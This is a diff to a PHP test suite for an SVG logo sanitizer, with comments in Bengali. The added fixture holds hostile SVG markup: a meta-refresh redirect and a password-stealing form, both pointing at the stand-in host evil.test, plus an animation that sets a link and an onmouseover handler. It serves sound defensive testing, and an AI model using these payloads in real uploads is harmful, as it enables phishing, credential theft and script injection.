@@ -43,6 +43,24 @@ final class ALogoCouldCarryAScriptTest extends TestCase
         </svg>
         SVG;
 
+    /**
+     * ⛔ নিরাপত্তা-নিরীক্ষা, ২৩ ডিসেম্বর ২০২৬ — কালো-তালিকা যা ধরত না: SVG-র ভিতরে HTML-এর ঘর (অন্য সাইটে পাঠানো meta refresh,
+     *    ফর্ম, base) আর এমন অ্যানিমেশন যা খোলা অবস্থায় href বা on…-ঘর বসায় (মান-এ "javascript:" লেখা নেই, তাই আগের নিয়ম দেখত না)।
+     */
+    private const SNEAKY = <<<'SVG'
+        <svg xmlns="http://www.w3.org/2000/svg" xmlns:h="http://www.w3.org/1999/xhtml" xmlns:xlink="http://www.w3.org/1999/xlink" width="120" height="40">
+          <rect id="mark" width="40" height="40" fill="#0e4b59"/>
+          <h:meta http-equiv="refresh" content="0;url=https://evil.test/login"/>
+          <h:form action="https://evil.test/steal"><h:input name="password"/></h:form>
+          <h:base href="https://evil.test/"/>
+          <a id="go"><text x="48" y="26">ABC</text>
+            <animate attributeName="xlink:href" values="https://evil.test/a" begin="0s"/>
+            <set attributeName="onmouseover" to="alert(1)"/>
+          </a>
+          <animate attributeName="width" from="40" to="60" dur="1s"/>
+        </svg>
+        SVG;
+
     private Company $company;
 
     private User $owner;
@@ -79,6 +97,21 @@ final class ALogoCouldCarryAScriptTest extends TestCase
         $this->assertStringContainsString('<rect id="mark"', $kept, '⛔ ছাঁটতে গিয়ে আঁকাটাই গেছে।');
         $this->assertStringContainsString('ABC', $kept, '⛔ ছাঁটতে গিয়ে লেখাটাই গেছে।');
         $this->assertStringStartsWith('<svg', $kept, '⛔ রাখা ফাইলটা SVG নয়।');
+    }
+
+    public function test_html_inside_an_svg_and_an_animation_that_sets_a_link_or_a_handler_are_cut_out(): void
+    {
+        $this->send($this->owner, UploadedFile::fake()->createWithContent('logo.svg', self::SNEAKY))
+            ->assertSessionHasNoErrors()->assertRedirect();
+
+        $kept = (string) Storage::disk('public')->get((string) $this->company->fresh()->logo_path);
+
+        foreach (['evil.test', 'http-equiv', '<h:', 'xhtml', 'onmouseover', 'attributeName="xlink:href"'] as $danger) {
+            $this->assertStringNotContainsStringIgnoringCase($danger, $kept, "⛔ রাখা লোগোয় এখনো {$danger}।");
+        }
+        $this->assertStringContainsString('<rect id="mark"', $kept, '⛔ ছাঁটতে গিয়ে আঁকাটাই গেছে।');
+        $this->assertStringContainsString('ABC', $kept);
+        $this->assertStringContainsString('attributeName="width"', $kept, '⛔ নিরীহ অ্যানিমেশনও গেছে।');
     }
 
     public function test_a_non_image_an_oversize_svg_and_an_oversize_picture_are_refused(): void
